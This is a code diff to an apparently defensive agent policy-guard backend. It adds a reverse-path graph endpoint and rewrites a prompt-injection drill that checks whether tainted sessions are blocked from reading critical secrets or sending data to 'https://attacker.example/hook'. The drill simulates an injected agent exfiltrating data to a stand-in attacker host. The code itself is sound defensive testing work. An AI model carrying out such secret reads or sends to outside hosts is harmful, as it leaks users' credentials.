@@ -18,13 +18,18 @@ from pathlib import Path
 from typing import Any
 
 import networkx as nx
-from fastapi import Depends, FastAPI, Header, HTTPException, Request, status
+from fastapi import Depends, FastAPI, Header, HTTPException, Query, Request, status
 from fastapi.middleware.cors import CORSMiddleware
 from fastapi.responses import JSONResponse
 from pydantic import BaseModel, ConfigDict, StrictBool
 
 from backend.audit_log import AuditLog, mask_secrets
-from backend.graph_engine import GraphEngine, compute_path, tool_grants_resource
+from backend.graph_engine import (
+    GraphEngine,
+    compute_path,
+    tool_grants_resource,
+    tool_reaches_secret,
+)
 from backend.policy_guard import (
     DEFAULT_DEMO_AGENT_ID,
     PolicyGuard,
@@ -554,42 +559,348 @@ def create_app(
             }
             return app_state.graph_engine.serialize()
 
+    @application.get("/graph/paths/to/{node_id}")
+    def get_paths_to_node(
+        node_id: str,
+        request: Request,
+        limit: int = Query(default=10, ge=1, le=50),
+    ) -> dict[str, Any]:
+        """Return upstream origin nodes and shortest directed paths to node_id."""
+        app_state = request.app.state
+        with app_state.lock:
+            try:
+                return app_state.graph_engine.reverse_paths_to(node_id, limit=limit)
+            except KeyError as exc:
+                raise HTTPException(
+                    status_code=status.HTTP_404_NOT_FOUND,
+                    detail=f"Unknown node: '{node_id}'",
+                ) from exc
+
     @application.post("/demo/drill/{agent_id}", dependencies=[Depends(verify_local_origin)])
     def run_drill(agent_id: str, request: Request) -> dict[str, Any]:
-        """Prompt-injection drill for any agent in the active map, via the real proxy."""
+        """Run benign (A), critical-secret R2 (B), and independent R4 (C) drills.
+
+        Each drill runs in its own fresh server-owned session through the real proxy.
+        Missing prerequisites return NOT_APPLICABLE instead of HTTP 400.
+        """
+        attacker_dest = "https://attacker.example/hook"
+
+        def _payload_for_tool(
+            app_state: Any,
+            tool_id: str,
+            *,
+            external: bool,
+            benign: bool,
+        ) -> dict[str, Any] | None:
+            if external:
+                return {"message": "drill"}
+            if tool_id in app_state.tools.registry:
+                if tool_id == "tool_repo":
+                    return {"filename": "README.md"}
+                if tool_id == "tool_ticket" and benign:
+                    return {"ticket_id": "normal"}
+            return None
+
         app_state = request.app.state
         with app_state.lock:
             graph = app_state.graph_engine.graph
             if agent_id not in graph or graph.nodes[agent_id].get("type") != "agent":
                 raise HTTPException(status_code=404, detail="Unknown agent")
+
+            guard_is_on = bool(app_state.guard.guard_on)
             reach = sorted(nx.descendants(graph, agent_id))
-            tools = [n for n in reach if graph.nodes[n]["type"] == "tool"]
-            untrusted = [t for t in tools if graph.nodes[t].get("untrusted_input")]
-            if not untrusted:
-                raise HTTPException(
-                    status_code=400,
-                    detail="This agent has no tool marked untrusted_input, so there is nothing to inject through.",
+            tools = [n for n in reach if graph.nodes[n].get("type") == "tool"]
+            untrusted_tools = [t for t in tools if graph.nodes[t].get("untrusted_input")]
+            external_tools = [t for t in tools if graph.nodes[t].get("external")]
+            benign_tools = [
+                t
+                for t in tools
+                if not graph.nodes[t].get("external") and not tool_reaches_secret(graph, t)
+            ]
+            critical_secrets = sorted(
+                n
+                for n in reach
+                if graph.nodes[n].get("type") == "secret"
+                and graph.nodes[n].get("sensitivity") == "critical"
+            )
+
+            drills: list[dict[str, Any]] = []
+            steps: list[dict[str, Any]] = []
+
+            # Drill A: Benign task in its own fresh session.
+            if not benign_tools:
+                drills.append(
+                    {
+                        "drill": "benign",
+                        "status": "NOT_APPLICABLE",
+                        "expected_rule": "ALLOW",
+                        "actual_rule": None,
+                        "http_status": None,
+                        "agent": agent_id,
+                        "tool": None,
+                        "resource": None,
+                        "destination": None,
+                        "taint_tool": None,
+                        "session_id": None,
+                        "missing_prerequisite": "Agent has no reachable non-external tool without a secret edge.",
+                        "explanation": "Skipped: no eligible benign tool exists for this agent in the active graph.",
+                    }
                 )
-            first_payload = {"filename": "README.md"} if untrusted[0] == "tool_repo" else None
-            calls = [("Read outside content", untrusted[0], None, None, first_payload)]
-            for secret in (n for n in reach if graph.nodes[n]["type"] == "secret"):
-                via = next((t for t in tools if tool_grants_resource(graph, t, secret)), None)
-                if via:
-                    calls.append((f"Try to read {graph.nodes[secret]['label']}", via, secret, None, None))
-            for tool in tools:
-                if graph.nodes[tool].get("external"):
-                    calls.append((f"Try to send out via {graph.nodes[tool]['label']}", tool, None,
-                                  "https://attacker.example/hook", {"message": "drill"}))
-            session_id = app_state.guard.create_session(agent_id)
-            steps = []
-            for label, tool, resource, destination, payload in calls:
-                code, data = _execute_proxy_call(
-                    app_state, agent_id=agent_id, session_id=session_id, tool=tool,
-                    resource=resource, destination=destination, payload=payload,
+            else:
+                b_tool = benign_tools[0]
+                b_session = app_state.guard.create_session(agent_id)
+                b_payload = _payload_for_tool(
+                    app_state, b_tool, external=False, benign=True
                 )
-                steps.append({"step": label, "tool": tool, "status_code": code,
-                              "allowed": data["allowed"], "rule": data["rule"]})
-            return {"agent": agent_id, "guard_on": app_state.guard.guard_on, "steps": steps}
+                b_code, b_data = _execute_proxy_call(
+                    app_state,
+                    agent_id=agent_id,
+                    session_id=b_session,
+                    tool=b_tool,
+                    payload=b_payload,
+                )
+                b_allowed = bool(b_data["allowed"])
+                b_rule = str(b_data["rule"])
+                drills.append(
+                    {
+                        "drill": "benign",
+                        "status": "ALLOW" if b_allowed else "DENY",
+                        "expected_rule": "ALLOW",
+                        "actual_rule": b_rule,
+                        "http_status": b_code,
+                        "agent": agent_id,
+                        "tool": b_tool,
+                        "resource": None,
+                        "destination": None,
+                        "taint_tool": None,
+                        "session_id": b_session,
+                        "missing_prerequisite": None,
+                        "explanation": (
+                            f"Permitted call to '{b_tool}' completed with {b_rule}."
+                            if b_allowed
+                            else f"Call to '{b_tool}' was denied with {b_rule}."
+                        ),
+                    }
+                )
+                steps.append(
+                    {
+                        "step": f"Benign task via {graph.nodes[b_tool].get('label', b_tool)}",
+                        "tool": b_tool,
+                        "status_code": b_code,
+                        "allowed": b_allowed,
+                        "rule": b_rule,
+                    }
+                )
+
+            # Drill B: Critical-secret protection (taint -> critical secret read) in a fresh session.
+            b_pair: tuple[str, str] | None = None
+            for secret in critical_secrets:
+                granting = sorted(
+                    t for t in tools if tool_grants_resource(graph, t, secret)
+                )
+                if granting:
+                    b_pair = (granting[0], secret)
+                    break
+
+            if not untrusted_tools:
+                missing_b = "Agent has no reachable tool with untrusted_input=true."
+            elif not critical_secrets:
+                missing_b = "Agent has no reachable critical secret (type='secret', sensitivity='critical')."
+            elif b_pair is None:
+                missing_b = "No reachable tool grants access to a reachable critical secret."
+            else:
+                missing_b = None
+
+            if missing_b is not None or b_pair is None:
+                drills.append(
+                    {
+                        "drill": "critical_secret",
+                        "status": "NOT_APPLICABLE",
+                        "expected_rule": "R2_TAINTED_CRITICAL_READ",
+                        "actual_rule": None,
+                        "http_status": None,
+                        "agent": agent_id,
+                        "tool": None,
+                        "resource": None,
+                        "destination": None,
+                        "taint_tool": None,
+                        "session_id": None,
+                        "missing_prerequisite": missing_b,
+                        "explanation": f"Skipped: {missing_b}",
+                    }
+                )
+            else:
+                taint_tool = untrusted_tools[0]
+                sec_tool, sec_res = b_pair
+                sec_session = app_state.guard.create_session(agent_id)
+                _execute_proxy_call(
+                    app_state,
+                    agent_id=agent_id,
+                    session_id=sec_session,
+                    tool=taint_tool,
+                    payload=_payload_for_tool(
+                        app_state, taint_tool, external=False, benign=False
+                    ),
+                )
+                s_code, s_data = _execute_proxy_call(
+                    app_state,
+                    agent_id=agent_id,
+                    session_id=sec_session,
+                    tool=sec_tool,
+                    resource=sec_res,
+                    payload=None,
+                )
+                s_allowed = bool(s_data["allowed"])
+                s_rule = str(s_data["rule"])
+                if not guard_is_on:
+                    sec_explanation = (
+                        f"Guard is OFF so R2 to R5 are not enforced; '{sec_tool}' requesting "
+                        f"'{sec_res}' after '{taint_tool}' returned {s_rule} (HTTP {s_code})."
+                    )
+                elif s_allowed:
+                    sec_explanation = (
+                        f"'{sec_tool}' requesting '{sec_res}' after '{taint_tool}' was allowed ({s_rule})."
+                    )
+                else:
+                    sec_explanation = (
+                        f"Tainted session (via '{taint_tool}') requesting critical secret "
+                        f"'{sec_res}' through '{sec_tool}' was blocked by {s_rule}."
+                    )
+                drills.append(
+                    {
+                        "drill": "critical_secret",
+                        "status": "ALLOW" if s_allowed else "DENY",
+                        "expected_rule": "R2_TAINTED_CRITICAL_READ",
+                        "actual_rule": s_rule,
+                        "http_status": s_code,
+                        "agent": agent_id,
+                        "tool": sec_tool,
+                        "resource": sec_res,
+                        "destination": None,
+                        "taint_tool": taint_tool,
+                        "session_id": sec_session,
+                        "missing_prerequisite": None,
+                        "explanation": sec_explanation,
+                    }
+                )
+                steps.append(
+                    {
+                        "step": f"Try to read {graph.nodes[sec_res].get('label', sec_res)}",
+                        "tool": sec_tool,
+                        "status_code": s_code,
+                        "allowed": s_allowed,
+                        "rule": s_rule,
+                    }
+                )
+
+            # Drill C: Independent R4 check (fresh session, taint -> NO secret read -> disallowed external destination).
+            disallowed_ext_tools = [
+                t
+                for t in external_tools
+                if attacker_dest not in graph.nodes[t].get("allow", [])
+            ]
+            if not untrusted_tools:
+                missing_c = "Agent has no reachable tool with untrusted_input=true."
+            elif not external_tools:
+                missing_c = "Agent has no reachable tool with external=true."
+            elif not disallowed_ext_tools:
+                missing_c = f"Every reachable external tool allows '{attacker_dest}'."
+            else:
+                missing_c = None
+
+            if missing_c is not None:
+                drills.append(
+                    {
+                        "drill": "r4_destination",
+                        "status": "NOT_APPLICABLE",
+                        "expected_rule": "R4_DESTINATION_NOT_ALLOWED",
+                        "actual_rule": None,
+                        "http_status": None,
+                        "agent": agent_id,
+                        "tool": None,
+                        "resource": None,
+                        "destination": None,
+                        "taint_tool": None,
+                        "session_id": None,
+                        "missing_prerequisite": missing_c,
+                        "explanation": f"Skipped: {missing_c}",
+                    }
+                )
+            else:
+                taint_tool = untrusted_tools[0]
+                ext_tool = disallowed_ext_tools[0]
+                ext_session = app_state.guard.create_session(agent_id)
+                _execute_proxy_call(
+                    app_state,
+                    agent_id=agent_id,
+                    session_id=ext_session,
+                    tool=taint_tool,
+                    payload=_payload_for_tool(
+                        app_state, taint_tool, external=False, benign=False
+                    ),
+                )
+                e_code, e_data = _execute_proxy_call(
+                    app_state,
+                    agent_id=agent_id,
+                    session_id=ext_session,
+                    tool=ext_tool,
+                    destination=attacker_dest,
+                    payload=_payload_for_tool(
+                        app_state, ext_tool, external=True, benign=False
+                    ),
+                )
+                e_allowed = bool(e_data["allowed"])
+                e_rule = str(e_data["rule"])
+                if not guard_is_on:
+                    ext_explanation = (
+                        f"Guard is OFF so R2 to R5 are not enforced; '{ext_tool}' sending to "
+                        f"'{attacker_dest}' in a tainted session (no secret read) returned "
+                        f"{e_rule} (HTTP {e_code})."
+                    )
+                elif e_allowed:
+                    ext_explanation = (
+                        f"'{ext_tool}' sending to '{attacker_dest}' after '{taint_tool}' "
+                        f"(with no secret read) was allowed ({e_rule})."
+                    )
+                else:
+                    ext_explanation = (
+                        f"Fresh tainted session (via '{taint_tool}', no secret read) calling "
+                        f"'{ext_tool}' with disallowed destination '{attacker_dest}' was "
+                        f"blocked by {e_rule}."
+                    )
+                drills.append(
+                    {
+                        "drill": "r4_destination",
+                        "status": "ALLOW" if e_allowed else "DENY",
+                        "expected_rule": "R4_DESTINATION_NOT_ALLOWED",
+                        "actual_rule": e_rule,
+                        "http_status": e_code,
+                        "agent": agent_id,
+                        "tool": ext_tool,
+                        "resource": None,
+                        "destination": attacker_dest,
+                        "taint_tool": taint_tool,
+                        "session_id": ext_session,
+                        "missing_prerequisite": None,
+                        "explanation": ext_explanation,
+                    }
+                )
+                steps.append(
+                    {
+                        "step": f"Try to send out via {graph.nodes[ext_tool].get('label', ext_tool)}",
+                        "tool": ext_tool,
+                        "status_code": e_code,
+                        "allowed": e_allowed,
+                        "rule": e_rule,
+                    }
+                )
+
+            return {
+                "agent": agent_id,
+                "guard_on": guard_is_on,
+                "drills": drills,
+                "steps": steps,
+            }
 
     @application.get("/guard")
     def get_guard_state(request: Request) -> dict[str, bool]:
